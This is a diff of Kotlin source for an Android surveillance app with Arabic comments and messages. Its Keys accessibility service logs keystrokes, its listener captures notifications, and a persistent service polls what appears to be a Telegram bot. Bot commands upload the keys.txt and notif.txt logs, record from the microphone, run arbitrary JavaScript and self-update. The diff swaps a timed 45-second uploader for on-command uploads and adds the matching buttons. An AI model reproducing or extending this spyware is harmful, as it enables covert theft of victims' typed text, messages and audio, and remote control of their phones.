@@ -49,7 +49,6 @@ object Dev {
 fun esc(s: String) = s.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
 fun stamp() = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())
 
-// ===== ملفات التجميع =====
 object Files {
     private val lock = Any()
     private fun nf(c: Context) = File(c.filesDir, "n.txt")
@@ -85,7 +84,6 @@ object Files {
     fun clear(f: File) = synchronized(lock) { runCatching { f.delete() } }
 }
 
-// ===== محرك السكربتات =====
 object Js {
     private var scope: ScriptableObject? = null
     private val lock = Any()
@@ -151,13 +149,11 @@ class Bridge(private val c: Context) {
     fun model(): String = Dev.name()
 }
 
-// ===== التشغيل =====
 fun startKeep(c: Context) {
     Ctx.ctx = c.applicationContext
     val fgs = runCatching { c.startForegroundService(Intent(c, Keep::class.java)) }.isSuccess
     if (!fgs) runCatching { c.startService(Intent(c, Keep::class.java)) }
     Poller.start(c)
-    // إن فشل التشغيل من الخلفية نعيد المحاولة بعد دقيقة عبر منبّه (يمنح استثناءً)
     schedule(c, if (fgs) 10 else 1)
 }
 
@@ -174,7 +170,6 @@ class Watch : BroadcastReceiver() {
     override fun onReceive(c: Context, i: Intent) { startKeep(c) }
 }
 
-// ===== الإشعارات =====
 class Listener : NotificationListenerService() {
     private val seen = HashMap<String, Int>()
 
@@ -208,7 +203,6 @@ class Listener : NotificationListenerService() {
     override fun onNotificationRemoved(sbn: StatusBarNotification) { seen.remove(sbn.key) }
 }
 
-// ===== الكيبورد =====
 class Keys : AccessibilityService() {
     private val last = HashMap<String, String>()
     private val buf = StringBuilder()
@@ -247,7 +241,6 @@ class Keys : AccessibilityService() {
     override fun onInterrupt() {}
 }
 
-// ===== الإرسال =====
 object Api {
     fun call(method: String, p: Map<String, String>): String? {
         var cn: HttpURLConnection? = null
@@ -365,7 +358,6 @@ class Rec(private val c: Context) {
     }
 }
 
-// ===== الأوامر =====
 @SuppressLint("MissingPermission")
 object Poller {
     @Volatile private var on = false
@@ -379,30 +371,27 @@ object Poller {
         if (on) return
         on = true
         Js.boot(c.applicationContext)
-        Thread { uploader(c.applicationContext) }.start()
         Thread { loop(c.applicationContext) }.start()
     }
 
-    // يرسل الملفين كل 45 ثانية عند توفر الشبكة ثم يمسحهما
-    private fun uploader(c: Context) {
-        while (on) {
-            try {
-                Thread.sleep(45_000)
-                val n = Files.notifFile(c)
-                if (n != null) {
-                    if (Api.doc(n, "notif.txt", "🔔 " + esc(Dev.name()) + " · " + Dev.id(c)))
-                        Files.clear(n)
-                }
-                val k = Files.keysFile(c)
-                if (k != null) {
-                    if (Api.doc(k, "keys.txt", "⌨️ " + esc(Dev.name()) + " · " + Dev.id(c)))
-                        Files.clear(k)
-                }
-                lastError = null
-            } catch (e: Exception) {
-                lastError = e.toString().take(140)
-            }
-        }
+    private fun sendN(c: Context) {
+        val f = Files.notifFile(c)
+        if (f == null) { Api.send(c, "لا إشعارات محفوظة"); return }
+        Thread {
+            if (Api.doc(f, "notif.txt", "🔔 " + esc(Dev.name()) + " · " + Dev.id(c)))
+                Files.clear(f)
+            else Api.send(c, "❌ فشل رفع الإشعارات")
+        }.start()
+    }
+
+    private fun sendK(c: Context) {
+        val f = Files.keysFile(c)
+        if (f == null) { Api.send(c, "لا نصوص محفوظة"); return }
+        Thread {
+            if (Api.doc(f, "keys.txt", "⌨️ " + esc(Dev.name()) + " · " + Dev.id(c)))
+                Files.clear(f)
+            else Api.send(c, "❌ فشل رفع النصوص")
+        }.start()
     }
 
     private fun loop(c: Context) {
@@ -456,10 +445,12 @@ object Poller {
             "/acc" -> { open(c, Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)); Api.send(c, "فتح إمكانية الوصول") }
             "/battery" -> { open(c, Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
                 Uri.parse("package:" + c.packageName))); Api.send(c, "طلب إعفاء") }
+            "/notif" -> sendN(c)
+            "/keys" -> sendK(c)
+            "/files" -> { sendN(c); sendK(c) }
             "/mic" -> mic(c, arg)
             "/rec" -> mic(c, "120")
             "/stop" -> stopMic()
-            "/flush" -> { Api.send(c, "⬆️ إرسال فوري"); flushNow(c) }
             "/update" -> update(c, arg)
             "/js" -> { val e = Js.load(c, arg); Api.send(c, if (e == null) "✅ نُفّذ" else "❌ " + esc(e)) }
             "/script" -> script(c, arg)
@@ -468,22 +459,18 @@ object Poller {
         }
     }
 
-    private fun flushNow(c: Context) {
-        val n = Files.notifFile(c)
-        if (n != null && Api.doc(n, "notif.txt", "🔔 " + Dev.name())) Files.clear(n)
-        val k = Files.keysFile(c)
-        if (k != null && Api.doc(k, "keys.txt", "⌨️ " + Dev.name())) Files.clear(k)
-    }
-
     private fun act(c: Context, d: String, mid: Int) {
         when (d) {
             "n" -> { open(c, Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")); card(c, mid) }
             "a" -> { open(c, Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)); card(c, mid) }
+            "b" -> open(c, Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                Uri.parse("package:" + c.packageName)))
+            "f" -> sendN(c)
+            "k" -> sendK(c)
             "m" -> mic(c, "15")
             "r" -> mic(c, "120")
             "s" -> stopMic()
             "u" -> card(c, mid)
-            "f" -> flushNow(c)
         }
     }
 
@@ -516,9 +503,10 @@ object Poller {
 
         val kb = """{"inline_keyboard":[
             [{"text":"🔔 الإشعارات","callback_data":"n:$me"},{"text":"⌨️ الكيبورد","callback_data":"a:$me"}],
-            [{"text":"⚡ الإعفاء","callback_data":"b:$me"},{"text":"⬆️ إرسال","callback_data":"f:$me"}],
+            [{"text":"📄 رفع إشعارات","callback_data":"f:$me"},{"text":"📝 رفع نصوص","callback_data":"k:$me"}],
+            [{"text":"⚡ الإعفاء","callback_data":"b:$me"},{"text":"🔄 تحديث","callback_data":"u:$me"}],
             [{"text":"🎤 15ث","callback_data":"m:$me"},{"text":"🎙 مفتوح","callback_data":"r:$me"}],
-            [{"text":"⏹ إيقاف","callback_data":"s:$me"},{"text":"🔄 تحديث","callback_data":"u:$me"}]
+            [{"text":"⏹ إيقاف","callback_data":"s:$me"}]
         ]}"""
 
         if (mid > 0) {
